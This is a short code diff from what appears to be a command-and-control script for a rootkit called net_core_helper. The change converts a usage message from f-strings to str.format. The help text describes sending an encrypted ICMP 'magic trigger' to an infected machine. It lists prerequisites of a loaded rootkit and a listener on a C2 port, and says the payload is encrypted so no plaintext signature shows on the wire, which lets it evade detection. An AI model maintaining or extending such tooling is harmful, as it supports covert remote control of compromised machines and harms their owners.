@@ -141,8 +141,8 @@ def send_magic_trigger(target_ip, count=3, interval=1.0):
 
 
 def show_usage():
-    print(f"""
-Use: sudo {sys.argv[0]} <TARGET_IP> [OPTIONS]
+    print("""
+Use: sudo {} <TARGET_IP> [OPTIONS]
 
 Arguments:
     TARGET_IP       IP of the machine infected with net_core_helper
@@ -156,14 +156,14 @@ Payload is chacha20-encrypted (seq + nonce + ciphertext); a plaintext
 signature never appears on the wire.
 
 Examples:
-    sudo {sys.argv[0]} 192.168.1.100
-    sudo {sys.argv[0]} 10.0.0.50 -c 5 -i 0.5
+    sudo {} 192.168.1.100
+    sudo {} 10.0.0.50 -c 5 -i 0.5
 
 Prerequisites:
     1. rootkit loaded on the target machine
     2. listener running on the C2 port (default 8443)
     3. TRIGGER_SECRET / ICMP_MAGIC_SEQ matching the module build
-    """)
+    """.format(sys.argv[0], sys.argv[0], sys.argv[0]))
 
 
 def main():
